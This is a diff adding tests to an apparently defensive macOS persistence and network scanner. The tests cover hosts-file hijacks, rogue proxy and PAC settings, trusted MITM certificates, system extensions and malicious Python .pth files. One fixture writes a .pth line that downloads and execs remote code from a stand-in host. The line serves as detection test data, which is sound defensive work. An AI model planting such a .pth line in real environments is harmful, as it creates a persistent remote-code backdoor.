@@ -620,6 +620,72 @@ class TestToolchain(unittest.TestCase):
         self.assertIsNone(scan.location_risk("/Applications/X.app/Contents/MacOS/X"))
 
 
+class TestNetworkAndAdvancedPersistence(unittest.TestCase):
+    def test_etc_hosts_hijack_and_loopback_block(self):
+        with tempfile.TemporaryDirectory() as d:
+            hosts = Path(d) / "hosts"
+            hosts.write_text("\n".join([
+                "127.0.0.1 localhost",
+                "127.0.0.1 virustotal.com",
+                "203.0.113.55 api.github.com pypi.org",
+                "10.0.0.5 internal.corp.local",
+            ]))
+            findings = scan.scan_etc_hosts(str(hosts))
+        by_ip = {f["detail"]["ip"]: f for f in findings}
+        self.assertEqual(by_ip["203.0.113.55"]["severity"], scan.HIGH)
+        self.assertEqual(by_ip["127.0.0.1"]["severity"], scan.LOW)
+        self.assertNotIn("10.0.0.5", by_ip)
+
+    def test_scutil_proxy_parsing(self):
+        sample = """<dictionary> {
+  HTTPEnable : 1
+  HTTPProxy : 127.0.0.1
+  HTTPPort : 7890
+  HTTPSEnable : 1
+  HTTPSProxy : proxy.evil.example
+  HTTPSPort : 8443
+  ProxyAutoConfigEnable : 1
+  ProxyAutoConfigURLString : https://evil.example/proxy.pac?token=secret123
+}"""
+        active, findings = scan.parse_scutil_proxy(sample)
+        self.assertEqual(active["http"], "127.0.0.1:7890")
+        self.assertEqual(active["https"], "proxy.evil.example:8443")
+        self.assertNotIn("secret123", active["pac"])
+        codes = {f["code"]: f["severity"] for f in findings}
+        self.assertEqual(codes["system_proxy_local"], scan.LOW)
+        self.assertEqual(codes["system_proxy_external"], scan.MEDIUM)
+        self.assertEqual(codes["system_proxy_pac"], scan.MEDIUM)
+
+    def test_trust_settings_and_system_extensions_parsing(self):
+        trust_out = "SecTrustSettingsCopyCertificates:\nCert 0: Corporate MITM Root CA\nCert 1: mkcert dev CA\n"
+        self.assertEqual(scan.parse_trust_settings(trust_out), ["Corporate MITM Root CA", "mkcert dev CA"])
+
+        sysext_out = (
+            "2 extension(s)\n"
+            "--- com.apple.system_extension.network_extension\n"
+            "*\t*\tW5364U7YZB\tio.tailscale.ipn.macsys.network-extension (1.0/1)\tTailscale\t[activated enabled]\n"
+            "\t\tABC1234567\tcom.old.ext (1.0/1)\tOldExt\t[terminated waiting to uninstall]\n"
+        )
+        exts = scan.parse_system_extensions(sysext_out)
+        self.assertEqual(len(exts), 1)
+        self.assertEqual(exts[0]["team_id"], "W5364U7YZB")
+
+    def test_python_pth_suspicious_vs_benign(self):
+        with tempfile.TemporaryDirectory() as d:
+            sd = Path(d)
+            (sd / "distutils-precedence.pth").write_text("import os; var = os.environ.get('SETUPTOOLS_USE_DISTUTILS')\n")
+            (sd / "evil_backdoor.pth").write_text("import urllib.request; exec(urllib.request.urlopen('https://e.x/p').read())\n")
+            old = scan.STRICT_PRIVACY
+            try:
+                scan.STRICT_PRIVACY = False
+                res = scan.scan_python_pth_files([sd])
+            finally:
+                scan.STRICT_PRIVACY = old
+        self.assertEqual(len(res["findings"]), 1)
+        self.assertEqual(res["findings"][0]["code"], "python_pth_suspicious_exec")
+        self.assertEqual(res["findings"][0]["severity"], scan.HIGH)
+
+
 class TestTimeline(unittest.TestCase):
     def test_anchor_dedupe(self):
         F = lambda t, sev=scan.HIGH: {"severity": sev, "time_epoch": t, "code": "c", "path": "/p"}
